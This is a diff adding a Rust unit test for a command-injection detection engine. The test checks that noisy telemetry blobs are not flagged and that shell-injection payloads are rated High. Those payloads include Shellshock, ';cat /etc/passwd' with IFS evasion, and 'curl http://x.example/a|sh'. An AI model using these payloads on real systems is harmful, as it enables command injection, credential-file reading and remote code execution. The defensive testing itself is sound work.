@@ -305,3 +305,70 @@ fn query_dsl_regex_row() {
     let got = engine().detect_field(&ctx, br#"{"name":{"$regex":"^a","$options":"i"}}"#);
     assert!(got.is_none(), "{got:?}");
 }
+
+/// #163 false positives: bot-telemetry blobs full of `;`, `|`, `` ` `` and
+/// `$(` hold command words (`id`, `cp`, `tr`, `cmd`) that no shell would
+/// run, because the text after them on their line does not parse as `sh`,
+/// or the command cannot do anything as written. Synthetic blobs with the
+/// same structure; the attacks beside them must stay `High`.
+#[test]
+fn shell_commands_must_be_runnable() {
+    let benign: &[(&str, &[u8])] = &[
+        // `{id` is one word in sh; zsh reads `{` as a group, never closed here.
+        ("brace word", b"k3p3i(j4s|{id>i}~TZ.W,Q0SgD!4553y_^<xjYokvZ"),
+        // a word after `)`, and `(` after a word, are syntax errors.
+        (
+            "word after )",
+            b"BtBbN)cp>4iQ6sr}sgrbDRq$`-(2D!%*R&_Sav^|KF)ZNR",
+        ),
+        (
+            "quoted ( then |",
+            b"5|dd uej/:\"i\"f^M\"(\"}*|I \"K6Y\"HLl\"Sr&<$-f+>J\"D(#/\"b",
+        ),
+        ("backtick body", b"pA>`h=zA=2#)mv>6z`mO|"),
+        // runs, but cannot do anything as written.
+        ("output to a directory", b"QtJT;ji2K ;tr>.&qADlB"),
+        ("interpreter, no input", b"5M|T-`CMd>D[`&(~"),
+        ("needs operands", b"Q;cp>4iQ6sr"),
+        ("reg, no subcommand", b"ReG 73lsZF/zZ l09XI"),
+        ("make, prose", b"photo-book|module | make it manually"),
+    ];
+    let engine = engine();
+    for &(label, input) in benign {
+        let rep = engine.inspect(input);
+        let shell = rep.findings.iter().find(|d| d.language == Language::Shell);
+        assert!(
+            shell.is_none_or(|d| d.finding.tier < Tier::Medium),
+            "{label}: {shell:?}"
+        );
+    }
+    assert_engine_detects(&[
+        // Command substitution also runs in PHP and Ruby code: its body
+        // is read on its own.
+        (b"<%= `id` %>", Language::Shell, Tier::High),
+        (
+            b"ob_start();echo `id`;$output=1;",
+            Language::Shell,
+            Tier::High,
+        ),
+        (
+            b"<language>$(echo x>webLib/x)</language>",
+            Language::Shell,
+            Tier::High,
+        ),
+        // The application writes the function name (Shellshock).
+        (b"() { :;}; /bin/sleep 15", Language::Shell, Tier::High),
+        // zsh runs `{id}`.
+        (b";{id}", Language::Shell, Tier::High),
+        // Empty commands, and a `)` closing the application's group.
+        (b"a; ;cat /etc/passwd", Language::Shell, Tier::High),
+        (b"1;cat /etc/passwd)", Language::Shell, Tier::High),
+        // A syntax error before the command is the application's text.
+        (b"x(y;cat /etc/passwd", Language::Shell, Tier::High),
+        (b";${IFS}cat${IFS}/etc/passwd", Language::Shell, Tier::High),
+        (b";sh</tmp/x", Language::Shell, Tier::High),
+        (b"curl http://x.example/a|sh", Language::Shell, Tier::High),
+        (b";make -f /tmp/x", Language::Shell, Tier::High),
+        (b"& ping -n 10 127.0.0.1 &", Language::Shell, Tier::High),
+    ]);
+}
